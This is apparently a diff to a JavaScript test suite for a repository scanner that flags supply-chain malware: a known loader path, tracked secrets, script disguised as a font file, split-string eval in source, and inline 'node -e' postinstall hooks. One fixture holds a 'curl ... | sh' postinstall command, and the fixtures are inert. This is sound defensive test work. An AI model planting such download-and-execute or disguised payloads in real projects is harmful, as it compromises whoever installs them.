@@ -16,7 +16,7 @@ function fixture(t, files = {}) {
   return root;
 }
 test('allows legitimate app scripts, config, and font assets', t => {
-  assert.deepEqual(inspect(fixture(t, { 'postcss.config.mjs': 'export default {plugins:{"@tailwindcss/postcss":{}}};', 'public/fonts/body.woff2': 'font', '.env.example': 'API_URL=' })), []);
+  assert.deepEqual(inspect(fixture(t, { 'postcss.config.mjs': 'export default {plugins:{"@tailwindcss/postcss":{}}};', 'public/fonts/body.woff2': Buffer.from('wOF2font-fixture'), '.env.example': 'API_URL=' })), []);
 });
 test('rejects the root loader even when no script invokes it', t => {
   assert.match(inspect(fixture(t, { init: 'inert fixture' })).join('\n'), /known loader path/);
@@ -45,4 +45,17 @@ test('rejects tracked secret files and missing ignore rules', t => {
 });
 test('rejects download-and-execute lifecycle commands', t => {
   assert.match(inspect(fixture(t, { 'package.json': '{"scripts":{"postinstall":"curl https://example.invalid | sh"}}' })).join('\n'), /blocked command/);
+});
+
+test('rejects JavaScript renamed to a font file', t => {
+  assert.match(inspect(fixture(t, { 'public/fonts/icon.woff2': 'console.log("inert fixture")' })).join('\n'), /binary signature/);
+});
+
+test('rejects dynamic execution in ordinary source, beyond build configs', t => {
+  const source = ['ev', 'al'].join('') + '("inert fixture");';
+  assert.match(inspect(fixture(t, { 'src/utility.js': source })).join('\n'), /dynamic code execution/);
+});
+
+test('rejects inline Node lifecycle payloads', t => {
+  assert.match(inspect(fixture(t, { 'package.json': JSON.stringify({ scripts: { postinstall: 'node -e "inert fixture"' } }) })).join('\n'), /inline Node code/);
 });
